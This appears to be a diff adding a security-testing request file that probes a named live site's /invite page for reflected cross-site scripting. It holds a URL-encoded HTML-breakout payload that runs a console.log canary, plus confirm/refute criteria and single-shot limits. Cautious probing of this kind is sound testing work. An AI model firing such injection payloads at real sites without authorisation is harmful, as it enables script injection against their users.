@@ -1,0 +1,21 @@
+# rxss-01 — /invite query-param reflection into the HTML page
+# Surface: /invite is one of only TWO text/html surfaces (clutch-deep 2026-12-10 L14-30).
+# NET-NEW: no pass checked whether a query param is server-reflected into /invite's HTML.
+# Operator fires as a TOP-LEVEL navigation in the built-in browser (logged-out, isolated pane).
+# Benign only: console.log canary, never alert/confirm/prompt. Single shot, >=2.5s pacing.
+
+# baseline (static page, no param)
+GET /invite HTTP/1.1
+Host: clutch.instant-gaming.com
+
+###
+
+# confirm (single changed variable: add ?code= carrying an HTML-breakout marker)
+GET /invite?code=%22%3E%3Cimg%20src%3Dx%20onerror%3Dconsole.log(%27ig-rxss-INV-7391%27)%3E HTTP/1.1
+Host: clutch.instant-gaming.com
+
+# ORACLE: view HTML source + devtools console.
+#   CONFIRM  = marker string lands UNENCODED inside the HTML body/attribute AND Content-Type is text/html
+#              AND console.log('ig-rxss-INV-7391') fires.
+#   REFUTE   = marker absent / HTML-entity-encoded, or the page is static (param ignored), or non-html CT.
+# STOP after this single navigation; if refuted, do not iterate payload encodings (page is static or encodes).
